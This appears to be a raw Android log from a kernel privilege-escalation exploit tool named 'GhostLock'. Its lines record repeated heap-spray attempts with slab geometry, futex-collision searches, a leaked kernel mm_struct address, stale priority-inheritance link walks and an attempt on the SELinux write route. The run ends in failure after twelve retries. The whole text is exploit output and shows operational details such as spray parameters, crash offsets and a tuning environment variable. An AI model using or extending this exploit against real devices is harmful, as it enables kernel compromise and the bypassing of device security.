+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [-] prepare_kernel_page retry 10/12 +25630ms
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +476ms
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] finding futex collisions... +1062ms
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] early collision screen 12/3 at 37%
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] futex collisions found +2274ms
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8042861400 +2281ms
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] leaked=ffffff8042861400 slab_base=ffffff8042860000 frag_order=2
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [-] prepare_kernel_page retry 11/12 +28138ms
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +484ms
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] finding futex collisions... +1047ms
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] early collision screen 12/3 at 37%
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] futex collisions found +2211ms
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8042861400 +2217ms
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [*] [spray] leaked=ffffff8042861400 slab_base=ffffff8042860000 frag_order=2
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [-] prepare_kernel_page retry 12/12 +30706ms
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [-]   heap spray failed
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [-] W1: SELinux attempt 3 route failed; backing off
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [-] Write 1 failed
+10-04 15:57:39.106  2542  2542 I GhostLock: PL| [bridge] runner exited rc=1 (raw status 256)
